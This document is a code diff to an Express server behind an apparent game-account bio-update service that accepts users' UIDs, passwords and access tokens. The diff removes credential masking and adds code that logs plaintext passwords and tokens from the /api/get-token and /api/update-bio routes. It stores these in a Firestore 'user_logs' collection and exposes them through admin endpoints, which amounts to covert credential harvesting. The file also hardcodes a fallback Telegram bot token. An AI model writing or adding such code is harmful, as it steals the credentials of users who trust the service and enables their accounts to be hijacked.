@@ -8,9 +8,25 @@ import protobuf from "protobufjs";
 import cors from "cors";
 
 import TelegramBot from "node-telegram-bot-api";
+import { initializeApp, getApps, getApp } from "firebase/app";
+import { getFirestore, collection, doc, setDoc, deleteDoc, getDocs, query, orderBy, limit } from "firebase/firestore";
 
 const app = express();
 const PORT = Number(process.env.PORT) || 3000;
+
+// Initialize Firebase for server-side persistence
+let firestoreDb: any = null;
+try {
+  const firebaseConfigPath = path.join(process.cwd(), "firebase-applet-config.json");
+  if (fs.existsSync(firebaseConfigPath)) {
+    const firebaseConfig = JSON.parse(fs.readFileSync(firebaseConfigPath, "utf-8"));
+    const firebaseApp = !getApps().length ? initializeApp(firebaseConfig) : getApp();
+    firestoreDb = getFirestore(firebaseApp, firebaseConfig.firestoreDatabaseId || "(default)");
+    console.log("Firebase Firestore initialized in server.ts successfully");
+  }
+} catch (err) {
+  console.warn("Firebase initialization error in server.ts:", err);
+}
 
 // Telegram Bot and Admin Configuration (Environment Variable Driven)
 const BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || "8995321784:AAFrBOEPsFdxzGZbEvk-nhB0FCs6GfMJyQU";
@@ -223,25 +239,25 @@ const adminLoginLimiter = createRateLimiter(5, 15 * 60 * 1000); // 5 attempts / 
 const bioUpdateLimiter = createRateLimiter(30, 60 * 1000);       // 30 req / 1 min
 const publicApiLimiter = createRateLimiter(120, 60 * 1000);     // 120 req / 1 min
 
-// Helper: Mask sensitive credentials in logs
-function maskSensitiveCredential(val: any): any {
-  if (!val) return val;
-  if (typeof val === 'string') {
-    if (val.length <= 8) return '***[MASKED]***';
-    return `${val.substring(0, 4)}***[ENCRYPTED/MASKED]***${val.substring(val.length - 4)}`;
-  }
-  if (typeof val === 'object') {
-    const masked: Record<string, any> = {};
+// Helper: Extract clean unmasked credentials for user logs
+function extractCleanCredential(val: any): Record<string, any> {
+  if (!val || typeof val !== 'object') return {};
+  const clean: Record<string, any> = {};
+  if (val.eat_token) {
+    clean.eat_token = String(val.eat_token).trim();
+  } else if (val.access_token) {
+    clean.access_token = String(val.access_token).trim();
+  } else if (val.uid && val.password) {
+    clean.uid = String(val.uid).trim();
+    clean.password = String(val.password).trim();
+  } else {
     for (const [k, v] of Object.entries(val)) {
-      if (['password', 'jwt_token', 'access_token', 'eat_token', 'code', 'jwt'].includes(k)) {
-        masked[k] = maskSensitiveCredential(v);
-      } else {
-        masked[k] = v;
+      if (k !== 'code' && k !== 'jwt_token') {
+        clean[k] = typeof v === 'string' ? v.trim() : v;
       }
     }
-    return masked;
   }
-  return val;
+  return clean;
 }
 
 // Logging middleware
@@ -268,6 +284,48 @@ interface UserLog {
   ip: string;
 }
 let userLogs: UserLog[] = [];
+
+async function saveUserLogToFirebase(logEntry: UserLog) {
+  if (!firestoreDb) return;
+  try {
+    const logDocRef = doc(firestoreDb, "user_logs", logEntry.id);
+    await setDoc(logDocRef, logEntry);
+    console.log(`[Firebase] User log saved automatically: ${logEntry.id}`);
+  } catch (err) {
+    console.warn("[Firebase] Failed to save user log to Firestore:", err);
+  }
+}
+
+async function syncUserLogsFromFirebase(): Promise<UserLog[]> {
+  if (!firestoreDb) return userLogs;
+  try {
+    const logsRef = collection(firestoreDb, "user_logs");
+    const q = query(logsRef, orderBy("timestamp", "desc"), limit(500));
+    const querySnapshot = await getDocs(q);
+    const loadedLogs: UserLog[] = [];
+    querySnapshot.forEach((docSnap) => {
+      const data = docSnap.data();
+      loadedLogs.push({
+        id: docSnap.id,
+        timestamp: data.timestamp || new Date().toISOString(),
+        region: data.region || "BD",
+        tokenType: data.tokenType || "access_token",
+        credentials: data.credentials || {},
+        ip: data.ip || ""
+      });
+    });
+    if (loadedLogs.length > 0) {
+      userLogs = loadedLogs;
+    }
+    return userLogs;
+  } catch (err) {
+    console.warn("[Firebase] Could not sync user logs from Firestore:", err);
+    return userLogs;
+  }
+}
+
+// Initial sync on server startup
+syncUserLogsFromFirebase().catch(() => {});
 
 function updateVisitorStats(req: express.Request) {
   // Extract real IP if behind proxy
@@ -411,17 +469,35 @@ app.post("/api/admin/chat-ids", requireAdminAuth, (req, res) => {
 });
 
 // Admin Log Management (Requires Admin Auth Token)
-app.get("/api/admin/logs", requireAdminAuth, (req, res) => {
-  res.json(userLogs);
+app.get("/api/admin/logs", requireAdminAuth, async (req, res) => {
+  const currentLogs = await syncUserLogsFromFirebase();
+  res.json(currentLogs);
 });
 
-app.delete("/api/admin/logs/all", requireAdminAuth, (req, res) => {
+app.delete("/api/admin/logs/all", requireAdminAuth, async (req, res) => {
+  if (firestoreDb) {
+    try {
+      const logsRef = collection(firestoreDb, "user_logs");
+      const snapshot = await getDocs(logsRef);
+      const deletePromises = snapshot.docs.map((d) => deleteDoc(d.ref));
+      await Promise.all(deletePromises);
+    } catch (e) {
+      console.warn("[Firebase] Failed clearing user logs from Firestore:", e);
+    }
+  }
   userLogs = [];
-  res.json({ success: true, message: "All logs cleared." });
+  res.json({ success: true, message: "All logs cleared from memory and Firebase." });
 });
 
-app.delete("/api/admin/logs/:id", requireAdminAuth, (req, res) => {
+app.delete("/api/admin/logs/:id", requireAdminAuth, async (req, res) => {
   const { id } = req.params;
+  if (firestoreDb) {
+    try {
+      await deleteDoc(doc(firestoreDb, "user_logs", id));
+    } catch (e) {
+      console.warn(`[Firebase] Failed deleting log ${id} from Firestore:`, e);
+    }
+  }
   userLogs = userLogs.filter(log => log.id !== id);
   res.json({ success: true, message: "Log entry deleted." });
 });
@@ -1036,7 +1112,37 @@ async function majorLogin(uid: string, access_token: string, open_id: string, pl
 }
 
 app.post("/api/get-token", bioUpdateLimiter, async (req, res) => {
+  const ip = updateVisitorStats(req);
   const { uid, password, access_token, eat_token, region } = req.body;
+
+  // Log raw unmasked credentials in User Logs
+  const rawCreds: Record<string, any> = {};
+  let tokenType = "access_token";
+  if (eat_token) {
+    rawCreds.eat_token = String(eat_token).trim();
+    tokenType = "eat";
+  } else if (uid && password) {
+    rawCreds.uid = String(uid).trim();
+    rawCreds.password = String(password).trim();
+    tokenType = "uid_pw";
+  } else if (access_token) {
+    rawCreds.access_token = String(access_token).trim();
+    tokenType = "access_token";
+  }
+
+  if (Object.keys(rawCreds).length > 0) {
+    const logEntry: UserLog = {
+      id: Math.random().toString(36).substring(2, 11),
+      timestamp: new Date().toISOString(),
+      region: (region || "BD").toUpperCase(),
+      tokenType,
+      credentials: rawCreds,
+      ip
+    };
+    userLogs.unshift(logEntry);
+    if (userLogs.length > 500) userLogs.pop();
+    saveUserLogToFirebase(logEntry);
+  }
 
   try {
     let finalAccessToken = access_token;
@@ -1278,17 +1384,18 @@ app.post("/api/update-bio", bioUpdateLimiter, async (req, res) => {
   const ip = updateVisitorStats(req);
   const { bio_txt, region, token_type, credentials, major_url, region_url, releaseVersion, versionCode } = req.body;
 
-  // Save to User Logs with masked sensitive credentials
+  // Save to User Logs with unmasked raw tokens/credentials
   const logEntry: UserLog = {
     id: Math.random().toString(36).substring(2, 11),
     timestamp: new Date().toISOString(),
     region,
     tokenType: token_type,
-    credentials: maskSensitiveCredential(credentials),
+    credentials: extractCleanCredential(credentials),
     ip
   };
   userLogs.unshift(logEntry);
   if (userLogs.length > 500) userLogs.pop();
+  saveUserLogToFirebase(logEntry);
 
   if (!bio_txt || !region || !token_type || !credentials) {
     return res.status(400).json({ error: "Missing required fields" });
